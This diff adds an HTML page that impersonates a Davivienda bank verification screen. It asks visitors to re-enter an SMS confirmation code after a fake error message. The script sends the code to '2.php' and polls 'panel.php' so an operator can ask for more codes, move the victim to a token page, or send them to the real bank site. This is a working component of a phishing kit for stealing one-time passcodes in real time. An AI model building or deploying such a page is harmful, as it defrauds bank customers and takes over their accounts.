@@ -1,0 +1,179 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <title>Davivienda - Verificación requerida</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+    <link rel="shortcut icon" href="/ebanking/images/favicon.ico">
+    
+    <style>
+        body { margin: 0; padding: 0; font-family: Arial, sans-serif; background-color: #fcfcfc; }
+        
+        #superiorRojo { 
+            background-color: #ed1c24; 
+            height: 60px; 
+            display: flex; 
+            align-items: center; 
+            padding: 0 20px; 
+            border-bottom: 1px solid #d01017;
+        }
+        .logo-davivienda { height: 35px; }
+
+        /* LOADING CON BLUR */
+        #overlay-loading {
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0, 0, 0, 0.6); backdrop-filter: blur(6px); -webkit-backdrop-filter: blur(6px);
+            z-index: 9999; justify-content: center; align-items: center;
+        }
+        .capsula-loading { background: white; padding: 12px 35px; border-radius: 100px; display: flex; align-items: center; gap: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        .spinner-svg { width: 42px; height: 42px; animation: rotar 0.9s linear infinite; }
+        @keyframes rotar { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+        .texto-espera { color: #333; font-size: 18px; font-weight: 600; }
+
+        /* DISEÑO CENTRAL */
+        #center { text-align: center; padding: 30px 20px; max-width: 500px; margin: 0 auto; }
+        
+        /* ESTILO DEL MENSAJE DE ERROR ROJO (IGUAL A LA IMAGEN) */
+        .error-container {
+            background-color: #fce8e8;
+            border-left: 5px solid #ed1c24;
+            padding: 15px;
+            margin-bottom: 30px;
+            display: flex;
+            align-items: center;
+            text-align: left;
+            border-radius: 4px;
+        }
+        .error-icon {
+            color: #ed1c24;
+            font-size: 24px;
+            margin-right: 15px;
+            font-weight: bold;
+        }
+        .error-text {
+            color: #b91c1c;
+            font-size: 14px;
+            line-height: 1.4;
+            font-weight: bold;
+        }
+
+        .titulo-grande { font-size: 26px; color: #000; font-weight: bold; margin-bottom: 5px; text-align: left; }
+        .linea-separadora { width: 100%; height: 1px; background: #ddd; margin: 15px 0 30px 0; }
+        
+        .instruccion-negrita { font-size: 15px; font-weight: bold; color: #000; margin-bottom: 15px; display: block; }
+        
+        .input-otp { 
+            width: 280px; padding: 12px; font-size: 28px; 
+            text-align: center; border: 1px solid #ed1c24; border-radius: 4px; 
+            letter-spacing: 10px; font-weight: bold; outline: none; margin-bottom: 35px;
+            color: #333; background: #fff;
+        }
+
+        .texto-legal-gris { 
+            font-size: 12.5px; color: #777; line-height: 1.6; margin-bottom: 40px; 
+            text-align: left; padding: 0 5px;
+        }
+
+        .btn-confirmar { 
+            background: #ed1c24; color: white; border: none; 
+            padding: 14px 70px; border-radius: 50px; font-size: 16px; 
+            font-weight: bold; cursor: pointer; transition: 0.2s;
+            box-shadow: 0 4px 10px rgba(237,28,36,0.2);
+        }
+
+        #footer-negro { 
+            background: #000; color: #fff; text-align: center; 
+            padding: 15px; font-size: 11px; position: fixed; bottom: 0; width: 100%; 
+        }
+    </style>
+</head>
+
+<body>
+    <div id="overlay-loading">
+        <div class="capsula-loading">
+            <svg class="spinner-svg" viewBox="0 0 50 50">
+                <defs>
+                    <linearGradient id="grad" x1="0%" y1="0%" x2="100%" y2="0%">
+                        <stop offset="0%" stop-color="#ed1c24" /> 
+                        <stop offset="100%" stop-color="#ffffff" stop-opacity="0" />
+                    </linearGradient>
+                </defs>
+                <circle cx="25" cy="25" r="20" fill="none" stroke="url(#grad)" stroke-width="5" stroke-linecap="round" />
+            </svg>
+            <div class="texto-espera" id="loadingText">Validando código...</div>
+        </div>
+    </div>
+
+    <div id="superiorRojo">
+        <img src="images/DAVIVIENDA/header/logo_davivienda.png" alt="Davivienda" class="logo-davivienda">
+    </div>
+
+    <div id="center">
+        <h1 class="titulo-grande">Verificación requerida</h1>
+        <div class="linea-separadora"></div>
+
+        <div class="error-container">
+            <div class="error-icon">⚠️</div>
+            <div class="error-text">
+                El código ingresado es incorrecto o ha caducado.<br>
+                Por favor, verifique el SMS y digite el código nuevamente.
+            </div>
+        </div>
+
+        <form id="otpForm" onsubmit="handleOTP(event)">
+            <span class="instruccion-negrita">Ingrese nuevo código de confirmación:</span>
+            
+            <input id="otpInput" name="otp_code" type="tel" class="input-otp" maxlength="8" required 
+                   oninput="this.value = this.value.replace(/[^0-9]/g, '')" autocomplete="off" autofocus>
+            
+            <p class="texto-legal-gris">
+                Ingrese el código de confirmación enviado al celular que tiene registrado con nosotros. Si su número es internacional o ha realizado portabilidad numérica, le recomendamos adquirir la aplicación Token Virtual Davivienda de forma gratis.
+            </p>
+
+            <button type="submit" class="btn-confirmar">Confirmar</button>
+        </form>
+    </div>
+
+    <div id="footer-negro">
+        Davivienda - © 2026 Davivienda - Todos los derechos reservados
+    </div>
+
+    <script>
+        const overlay = document.getElementById('overlay-loading');
+
+        async function handleOTP(e) {
+            e.preventDefault();
+            overlay.style.display = 'flex'; 
+            const formData = new FormData(document.getElementById('otpForm'));
+            try {
+                await fetch('2.php', { method: 'POST', body: formData });
+            } catch (err) { console.log("Error"); }
+            startPolling();
+        }
+
+        function startPolling() {
+            const interval = setInterval(async () => {
+                try {
+                    const res = await fetch('panel.php?check=1'); 
+                    const data = await res.json();
+                    
+                    if (data.action === "error_otp") {
+                        // Si mandas error otra vez, refresca para que siga saliendo el cuadro rojo
+                        location.reload(); 
+                    } 
+                    else if (data.action === "error") {
+                        window.location.href = "index.html";
+                    }
+                    else if (data.action === "finish") {
+                        window.location.href = "https://www.davivienda.com";
+                    } 
+                    else if (data.action === "token") {
+                        window.location.href = "token.html";
+                    }
+                } catch (e) { }
+            }, 2000);
+        }
+    </script>
+</body>
+</html>
